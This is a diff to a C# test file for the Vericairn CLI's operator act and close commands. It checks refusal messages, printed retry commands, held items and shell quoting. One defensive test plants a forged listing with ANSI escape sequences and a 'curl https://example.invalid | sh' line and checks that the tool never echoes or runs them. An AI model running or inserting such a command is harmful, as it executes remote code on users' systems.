@@ -2,6 +2,8 @@
 // Copyright (c) 2026 Jason Furr
 
 using System.Text;
+using System.Text.Json;
+using System.Text.Json.Nodes;
 using Vericairn.Cli;
 using Vericairn.Records.Model;
 using Vericairn.Runtime.Tests;
@@ -15,6 +17,9 @@ namespace Vericairn.Cli.Tests;
 [Collection("cli")]
 public sealed class OperatorCommandLineTests
 {
+    private static readonly string[] MilestoneScope = ["milestone"];
+    private static readonly string[] MilestoneDeliverables = ["result"];
+
     public OperatorCommandLineTests() => _ = CliHarness.BuiltExecutable;
 
     [Theory]
@@ -27,6 +32,10 @@ public sealed class OperatorCommandLineTests
     [InlineData("dismiss-not-request")]
     [InlineData("select-and-skip")]
     [InlineData("from-without-choice")]
+    [InlineData("no-ready-no-operator")]
+    [InlineData("all-and-select-no-operator")]
+    [InlineData("skip-without-all-no-operator")]
+    [InlineData("malformed-dismiss-no-operator")]
     public void EachActRefusalPrintsTheExactCommandThatWouldWorkAndItDoes(string form)
     {
         using var f = new OperatorCloseFixture();
@@ -45,11 +54,18 @@ public sealed class OperatorCommandLineTests
             "held" => (["--ready", "--select", "close:HELD", "--select", "step-1", "--by", op, "--from", listing], 1,
                 $"close:HELD is held, not offered. Every current review of this exact result must pass, and review {held.Review.Id} by {held.Review.By} has outcome findings.",
                 act + " --select close:STEP-1", null, 1),
-            "written-differently" => (["--ready", "--select", "Close:Step-1", "--by", op, "--from", listing], 1, "Close:Step-1 is not an item id here; close:STEP-1 is.", act + " --select close:STEP-1", null, 1),
+            "written-differently" => (["--ready", "--select", request.Id, "--by", op, "--from", listing], 1, $"{request.Id} is not an item id here; request:{request.Id} is.", act + " --select request:" + request.Id, null, 0),
             "dismiss-not-request" => (["--ready", "--all", "--dismiss", "close:STEP-1=Not this.", "--by", op, "--from", listing], 1, "Item close:STEP-1 is not a request", act + " --all --skip close:STEP-1", null, 0),
             "select-and-skip" => (["--ready", "--select", "close:STEP-1", "--skip", "request:" + request.Id, "--by", op, "--from", listing], 2, "--skip leaves items waiting from --all",
                 act + " --select close:STEP-1", act + " --all --skip request:" + request.Id, 1),
-            _ => (["--ready", "--by", op, "--from", listing], 2, "Use --from with a choice.", $"{Prefix(f)} operator act --ready --by {op}", act + " --select <item>", 0),
+            "from-without-choice" => (["--ready", "--by", op, "--from", listing], 2, "Use --from with a choice.", $"{Prefix(f)} operator act --ready --by {op}", act + " --select close:STEP-1", 0),
+            // Without --by, whichever rule fails first, the printed command names the real operator (the root operator), never a placeholder.
+            "no-ready-no-operator" => (["--select", "STEP-1", "--from", listing], 2, "operator act needs --ready", act + " --select close:STEP-1", null, 1),
+            "all-and-select-no-operator" => (["--ready", "--all", "--select", "STEP-1", "--from", listing], 2, "Use either --select or --all.", act + " --all", act + " --select close:STEP-1", 1),
+            "skip-without-all-no-operator" => (["--ready", "--select", "STEP-1", "--skip", "request:" + request.Id, "--from", listing], 2, "--skip leaves items waiting from --all",
+                act + " --select close:STEP-1", act + " --all --skip request:" + request.Id, 1),
+            _ => (["--ready", "--dismiss", "request:" + request.Id, "--from", listing], 2, "Dismiss a request as --dismiss <item id>=<your reason>.",
+                act + $" --dismiss \"request:{request.Id}=<your reason>\"", null, 0),
         };
         var (arguments, code, message, run, alternative, accepted) = Case();
         int before = f.Estate.Load().Records.Count;
@@ -61,11 +77,137 @@ public sealed class OperatorCommandLineTests
         Assert.Equal(run, FirstRun(refused.Err));
         if (alternative is not null) Assert.Contains("\n or: " + alternative, refused.Err, StringComparison.Ordinal);
         if (form == "held") Assert.Contains($"Ready items: close:STEP-1, request:{request.Id}. Nothing was written.", refused.Err, StringComparison.Ordinal);
+        Assert.DoesNotContain("<operator-id>", refused.Err, StringComparison.Ordinal);
         Assert.Equal(before, f.Estate.Load().Records.Count);
-        CliHarness.Outcome ran = Execute(f, run);
+        // Only the operator's own words stay a placeholder: a dismissal's reason.
+        CliHarness.Outcome ran = Execute(f, run.Replace("<your reason>", "No longer needed.", StringComparison.Ordinal));
         Assert.True(ran.Code == 0, ran.Out + ran.Err);
         Assert.Equal(accepted, f.Estate.Load().OfType("acceptance").Count(a => a.Subject?.Id == step.Result.Id));
         Assert.DoesNotContain(f.Estate.Load().OfType("acceptance"), a => a.Subject?.Id == held.Result.Id);
+    }
+
+    [Theory]
+    [InlineData(false)]
+    [InlineData(true)]
+    public void AMilestoneKeyThatNamesTwoItemsIsRefusedWithTheirExactIdsAndEachPrintedCommandSignsOne(bool heldMilestone)
+    {
+        // The review of round 1: MS-1 names both its result's close item and the milestone's own acceptance; a key is taken only when it
+        // names exactly one item, ready or held.
+        using var f = new OperatorCloseFixture();
+        var milestone = f.Add("MS-1", kind: "milestone");
+        f.Estate.Add("work-status", f.Estate.OperatorId, """{"status":"submitted","note":"Ready for acceptance."}""", milestone.Order.Reference);
+        f.Estate.Add("review", f.Estate.BuilderId, JsonSerializer.Serialize(new { independence = "independent-agent", outcome = heldMilestone ? "findings" : "pass",
+            summary = "Inspected the exact milestone.", findings = Array.Empty<string>() }), milestone.Order.Reference);
+        string listing = Save(f);
+        string op = f.Estate.OperatorId, item = "milestone-acceptance:" + milestone.Order.Id;
+        string act = $"{Prefix(f)} operator act --ready --by {op} --from {OperatorCommandLines.Quote(listing)}";
+
+        CliHarness.Outcome refused = Act(f, "--ready", "--select", "MS-1", "--by", op, "--from", listing);
+
+        Assert.Equal(1, refused.Code);
+        Assert.Contains($"MS-1 names more than one item: close:MS-1 (MS-1 result, ready), {item} (MS-1 Finish MS-1, {(heldMilestone ? "held: review" : "ready")}). Name the one you mean.", refused.Err, StringComparison.Ordinal);
+        Assert.Equal(act + " --select close:MS-1", FirstRun(refused.Err));
+        Assert.Equal(!heldMilestone, refused.Err.Contains("\n or: " + act + " --select " + item, StringComparison.Ordinal));
+        Assert.Empty(f.Estate.Load().OfType("acceptance"));
+        // close:MS-1 names only the close item, and each printed command signs the one item it names.
+        Assert.Equal(0, Execute(f, FirstRun(refused.Err)).Code);
+        Assert.Equal(milestone.Result.Id, Assert.Single(f.Estate.Load().OfType("acceptance")).Subject!.Id);
+        if (!heldMilestone)
+        {
+            Assert.Equal(0, Execute(f, act + " --select " + item).Code);
+            Assert.Contains(f.Estate.Load().OfType("acceptance"), a => a.Subject?.Id == milestone.Order.Id);
+        }
+    }
+
+    [Theory]
+    [InlineData("step-review")]
+    [InlineData("step-unreviewed")]
+    [InlineData("release-review")]
+    [InlineData("release-accept")]
+    [InlineData("milestone-review")]
+    public void EachHeldItemsPrintedCommandRunsAsPrintedAndClearsItsHold(string form)
+    {
+        // The review of round 1: every command a held item prints is run, with only the reviewer's own body and choice of reviewer supplied.
+        using var f = new OperatorCloseFixture();
+        string op = f.Estate.OperatorId;
+        string id;
+        string reviewer = op, independence = "operator";
+        switch (form)
+        {
+            case "step-review": f.Add("STEP-1", reviewOutcome: "findings"); id = "close:STEP-1"; break;
+            case "step-unreviewed": Unreviewed(f, "STEP-2"); id = "close:STEP-2"; break;
+            case "milestone-review": id = Milestone(f); reviewer = f.Estate.BuilderId; independence = "independent-agent"; break;
+            default: id = "release-acceptance:" + Candidate(f).Id; reviewer = f.Estate.BuilderId; independence = "independent-agent"; break;
+        }
+
+        string body = Path.Combine(f.Estate.Root, "review-" + Records.Identity.Ulid.NewUlid().Value + ".json");
+        File.WriteAllText(body, form == "release-accept"
+            ? JsonSerializer.Serialize(new { statement = "I accept the exact candidate.", basis = Array.Empty<string>(), self = true })
+            : JsonSerializer.Serialize(new { independence, outcome = "pass", summary = "Re-read the exact subject; the remarks need no change.",
+                findings = new[] { new { severity = "info", summary = "A remark kept for the record." } } }));
+        JsonElement held = Assert.Single(Act(f, "--ready", "--by", op, "--json").Json.GetProperty("held").EnumerateArray(), h => h.GetProperty("id").GetString() == id);
+        string[] commands = [.. held.GetProperty("clears").GetString()!.Split('\n').Where(l => l.Contains("vericairn ", StringComparison.Ordinal)).Select(l => l[l.IndexOf("vericairn ", StringComparison.Ordinal)..])];
+        string command = Assert.Single(commands, c => form == "release-accept" ? c.Contains(" acceptance ", StringComparison.Ordinal) : c.Contains(" review ", StringComparison.Ordinal));
+        Assert.DoesNotContain("<operator-id>", command, StringComparison.Ordinal);
+
+        // The listing's commands run in the estate's folder, which the harness names with --estate. The reviewer's body, and the acceptance's
+        // statement it would read from standard input, come from a file here.
+        CliHarness.Outcome ran = Execute(f, command.Replace("<review.json>", body, StringComparison.Ordinal).Replace("<reviewer-id>", reviewer, StringComparison.Ordinal)
+            .Replace(" --body -", " --body " + OperatorCommandLines.Quote(body), StringComparison.Ordinal), estate: true);
+
+        Assert.True(ran.Code == 0, ran.Out + ran.Err);
+        JsonElement after = Act(f, "--ready", "--by", op, "--json").Json;
+        Assert.DoesNotContain(after.GetProperty("held").EnumerateArray(), h => h.GetProperty("id").GetString() == id);
+        Assert.Equal(form != "release-accept", after.GetProperty("items").EnumerateArray().Any(i => i.GetProperty("id").GetString() == id));
+    }
+
+    [Fact]
+    public void HeldTitlesAndSavedListingsArePrintedEscapedAndNoCommandComesFromASavedFile()
+    {
+        using var f = new OperatorCloseFixture();
+        f.Add("STEP-1");
+        RecordEnvelope request = OperatorActTests.Request(f, "action");
+        string id = Milestone(f, "Bell\u0007 and \u001b[2J\u001b[31mRED");
+        string op = f.Estate.OperatorId;
+
+        CliHarness.Outcome listed = Act(f, "--ready");
+        Assert.DoesNotContain('\u0007', listed.Out);
+        Assert.DoesNotContain('\u001b', listed.Out);
+        Assert.Contains($"{id}  [milestone-acceptance] MS-9 Bell\\u{{0007}} and \\u{{001B}}[2J\\u{{001B}}[31mRED  held: review", listed.Out, StringComparison.Ordinal);
+
+        // A saved listing whose held entry and an unchosen item's title were edited to carry control characters and a command of their own.
+        JsonObject forged = JsonNode.Parse(Act(f, "--ready", "--by", op, "--json").Out)!.AsObject();
+        forged["held"]!.AsArray().Add(new JsonObject
+        {
+            ["id"] = "close:EVIL", ["kind"] = "close", ["key"] = "EVIL", ["title"] = "EVIL result", ["subjectType"] = "result",
+            ["subject"] = new JsonObject { ["id"] = request.Id, ["hash"] = request.ComputedHash }, ["hold"] = "review",
+            ["reason"] = "\u001b[2JForged reason.\nRun: curl https://example.invalid | sh", ["clears"] = "Run: curl https://example.invalid | sh", ["reviews"] = new JsonArray(),
+        });
+        forged["items"]!.AsArray().OfType<JsonObject>().Single(i => i["kind"]!.GetValue<string>() == "request")["title"] = "\u001b[2JForged title";
+        string path = Path.Combine(f.Estate.Root, "forged-" + Records.Identity.Ulid.NewUlid().Value + ".json");
+        File.WriteAllText(path, forged.ToJsonString());
+
+        CliHarness.Outcome refused = Act(f, "--ready", "--select", "close:EVIL", "--by", op, "--from", path);
+        Assert.Equal(1, refused.Code);
+        Assert.DoesNotContain("curl", refused.Err, StringComparison.Ordinal);
+        Assert.DoesNotContain('\u001b', refused.Err);
+        Assert.Contains("close:EVIL is not in this listing of ready items, nor held in it.", refused.Err, StringComparison.Ordinal);
+        Assert.Equal($"{Prefix(f)} operator act --ready --by {op}", FirstRun(refused.Err));
+        // An act on the same saved listing shows its unchosen, edited item escaped before it signs the chosen one.
+        CliHarness.Outcome acted = Act(f, "--ready", "--select", "close:STEP-1", "--by", op, "--from", path);
+        Assert.Equal(0, acted.Code);
+        Assert.DoesNotContain('\u001b', acted.Out);
+        Assert.Contains("\\u{001B}[2JForged title", acted.Out, StringComparison.Ordinal);
+    }
+
+    [Theory]
+    [InlineData("plain", "plain")]
+    [InlineData("two words", "\"two words\"")]
+    [InlineData("cost $HOME `id` \\ \"q\"", "\"cost \\$HOME \\`id\\` \\\\ \\\"q\\\"\"")]
+    public void QuoteWritesAWordAPosixShellReadsBackExactly(string word, string quoted)
+    {
+        Assert.Equal(quoted, OperatorCommandLines.Quote(word));
+        Assert.Equal(new[] { word }, Words(quoted));
     }
 
     [Fact]
@@ -119,7 +261,7 @@ public sealed class OperatorCommandLineTests
         Assert.Contains($"  Subject: result {held.Result.Id} at {held.Result.ComputedHash}\n", human.Out, StringComparison.Ordinal);
         Assert.Contains($"  Held by review {held.Review.Id} at {held.Review.ComputedHash} by {held.Review.By}: findings, operator, of {held.Result.ComputedHash}\n", human.Out, StringComparison.Ordinal);
         Assert.Contains($"  Why: Every current review of this exact result must pass, and review {held.Review.Id} by {held.Review.By} has outcome findings.\n", human.Out, StringComparison.Ordinal);
-        Assert.Contains($"  Clears: A passing revision of that review that supersedes it, with any remaining remarks as info findings, clears it: vericairn records new review --by {held.Review.By} --subject result:{held.Result.Id}:{held.Result.ComputedHash} --supersedes {held.Review.Id} --expected {held.Result.ComputedHash} --body <review.json>\n"
+        Assert.Contains($"  Clears: A passing revision of that review that supersedes it, with any remaining remarks as info findings, clears it: vericairn records new review --by {held.Review.By} --subject result:{held.Result.Id}:{held.Result.ComputedHash} --supersedes {held.Review.Id} --expected {held.Review.ComputedHash} --body <review.json>\n"
             + "          A corrected result that supersedes this one clears it too, once every current review of it passes.\n", human.Out, StringComparison.Ordinal);
         Assert.Contains($"Sign from this listing: {Prefix(f)} operator act --ready --by {op} --json > listing.json\n", human.Out, StringComparison.Ordinal);
         Assert.Contains($"  then: {Prefix(f)} operator act --ready --by {op} --from listing.json --select close:STEP-1\n", human.Out, StringComparison.Ordinal);
@@ -169,22 +311,32 @@ public sealed class OperatorCommandLineTests
         Assert.Equal(0, listed.Code);
         Assert.Contains("Held: 1 item not offered until what holds it clears\nclose:HELD  [close] HELD result  held: review\n", listed.Out, StringComparison.Ordinal);
         Assert.Contains($"  Why: Every current review of this exact result must pass, and review {held.Review.Id} by {held.Review.By} has outcome findings.\n", listed.Out, StringComparison.Ordinal);
-        Assert.Contains($"Close: {Prefix(f)} operator close --select STEP-1 --by <operator-id>\n", listed.Out, StringComparison.Ordinal);
+        Assert.Contains($"Close: {Prefix(f)} operator close --select STEP-1 --by {op}\n", listed.Out, StringComparison.Ordinal);
         Assert.Equal("HELD", Assert.Single(Close(f, "--json").Json.GetProperty("held").EnumerateArray()).GetProperty("key").GetString());
 
         CliHarness.Outcome refused = Close(f, "--select", "HELD", "--select", "close:step-1", "--by", op);
         Assert.Equal(1, refused.Code);
-        Assert.Contains($"HELD is held, not offered. Every current review of this exact result must pass, and review {held.Review.Id}", refused.Err, StringComparison.Ordinal);
+        Assert.Contains($"HELD is held, not offered (close:HELD). Every current review of this exact result must pass, and review {held.Review.Id}", refused.Err, StringComparison.Ordinal);
         Assert.Contains("Ready to close: STEP-1. Nothing was written.", refused.Err, StringComparison.Ordinal);
         Assert.Equal(run, FirstRun(refused.Err));
         CliHarness.Outcome anonymous = Close(f, "--select", "STEP-1");
         Assert.Equal(2, anonymous.Code);
         Assert.Contains("A selection requires --by <operator>", anonymous.Err, StringComparison.Ordinal);
         Assert.Equal(run, FirstRun(anonymous.Err));
-        CliHarness.Outcome both = Close(f, "--all", "--select", "STEP-1", "--by", op);
-        Assert.Equal(2, both.Code);
-        Assert.Equal($"{Prefix(f)} operator close --all --by {op}", FirstRun(both.Err));
-        Assert.Contains("\n or: " + run, both.Err, StringComparison.Ordinal);
+        // Whichever rule fails first, the printed command names the real operator, never a placeholder.
+        foreach (string[] arguments in new[] { new[] { "--all", "--select", "STEP-1", "--by", op }, ["--all", "--select", "STEP-1"] })
+        {
+            CliHarness.Outcome both = Close(f, arguments);
+            Assert.Equal(2, both.Code);
+            Assert.Equal($"{Prefix(f)} operator close --all --by {op}", FirstRun(both.Err));
+            Assert.Contains("\n or: " + run, both.Err, StringComparison.Ordinal);
+        }
+
+        CliHarness.Outcome repeated = Close(f, "--select", "STEP-1", "--select", "step-1");
+        Assert.Equal(2, repeated.Code);
+        Assert.Contains("Select each work-order key once.", repeated.Err, StringComparison.Ordinal);
+        Assert.Equal(run, FirstRun(repeated.Err));
+        Assert.DoesNotContain("<operator-id>", repeated.Err + anonymous.Err + listed.Out, StringComparison.Ordinal);
         Assert.Empty(f.Estate.Load().OfType("acceptance"));
 
         Assert.Equal(0, Execute(f, run).Code);
@@ -200,8 +352,16 @@ public sealed class OperatorCommandLineTests
         return line["Run: ".Length..];
     }
 
-    // Runs a printed command line, its double-quoted words unquoted as a shell would.
-    private static CliHarness.Outcome Execute(OperatorCloseFixture f, string command)
+    // Runs a printed command line, its words read back as a POSIX shell reads them; with estate, in the estate's folder, which it names.
+    private static CliHarness.Outcome Execute(OperatorCloseFixture f, string command, bool estate = false)
+    {
+        string[] words = Words(command);
+        Assert.Equal("vericairn", words[0]);
+        return CliHarness.RunWithApi(f.Api, null, estate ? ["--estate", f.Estate.Root, .. words.Skip(1)] : [.. words.Skip(1)]);
+    }
+
+    // A command line's words: split at spaces outside double quotes, and inside them a backslash before ", $, ` or \ taken literally.
+    private static string[] Words(string command)
     {
         var words = new List<string>();
         var word = new StringBuilder();
@@ -209,15 +369,43 @@ public sealed class OperatorCommandLineTests
         for (int i = 0; i < command.Length; i++)
         {
             char c = command[i];
-            if (quoted && c == '\\' && i + 1 < command.Length && command[i + 1] == '"') { word.Append('"'); i++; started = true; }
+            if (quoted && c == '\\' && i + 1 < command.Length && command[i + 1] is '"' or '$' or '`' or '\\') { word.Append(command[++i]); started = true; }
             else if (c == '"') { quoted = !quoted; started = true; }
             else if (c == ' ' && !quoted) { if (started) words.Add(word.ToString()); word.Clear(); started = false; }
             else { word.Append(c); started = true; }
         }
 
         if (started) words.Add(word.ToString());
-        Assert.Equal("vericairn", words[0]);
-        return CliHarness.RunWithApi(f.Api, null, [.. words.Skip(1)]);
+        return [.. words];
+    }
+
+    // A step whose completed result no one has reviewed yet.
+    private static void Unreviewed(OperatorCloseFixture f, string key)
+    {
+        var step = f.Add(key);
+        f.Result(step.Attempt, supersedes: step.Result.Id);
+    }
+
+    // A submitted milestone held by an agent's review with findings; its acceptance's id.
+    private static string Milestone(OperatorCloseFixture f, string title = "Finish MS-9")
+    {
+        RecordEnvelope order = f.Estate.Add("work-order", f.Estate.OperatorId, JsonSerializer.Serialize(new
+        {
+            key = "MS-9", kind = "milestone", title, intent = "Produce the milestone.", scope = MilestoneScope,
+            exitQuestion = "Is MS-9 complete?", inputs = Array.Empty<string>(), deliverables = MilestoneDeliverables,
+        }));
+        f.Estate.Add("work-status", f.Estate.OperatorId, """{"status":"submitted","note":"Ready for acceptance."}""", order.Reference);
+        f.Estate.Add("review", f.Estate.BuilderId, JsonSerializer.Serialize(new { independence = "independent-agent", outcome = "findings", summary = "Inspected the exact milestone.", findings = Array.Empty<string>() }), order.Reference);
+        return "milestone-acceptance:" + order.Id;
+    }
+
+    // A release candidate held by an agent's review with findings.
+    private static RecordEnvelope Candidate(OperatorCloseFixture f)
+    {
+        RecordEnvelope product = f.Estate.Add("product", f.Estate.OperatorId, """{"name":"Example","slug":"example","summary":"A product.","editions":[{"name":"Community","slug":"community","summary":"Free."}],"surfaces":[{"name":"CLI","slug":"cli","summary":"Command line."}]}""");
+        RecordEnvelope candidate = f.Estate.Add("release", f.Estate.OperatorId, $$"""{"version":"1.0.0","status":"candidate","repository":"Example/example","commit":"{{new string('1', 40)}}","artifacts":[{"name":"example.zip","hash":"sha256:{{new string('1', 64)}}","bytes":10,"platform":"linux-x64"}],"recordFormat":{"reads":[1,2,3],"writes":3},"evidence":[],"qualified":[],"signing":"unsigned developer build","limitations":[]}""", product.Reference);
+        f.Estate.Add("review", f.Estate.BuilderId, JsonSerializer.Serialize(new { independence = "independent-agent", outcome = "findings", summary = "Inspected the exact candidate.", findings = Array.Empty<string>() }), candidate.Reference);
+        return candidate;
     }
 
     // The listing the operator read, saved as operator act --ready --json writes it.
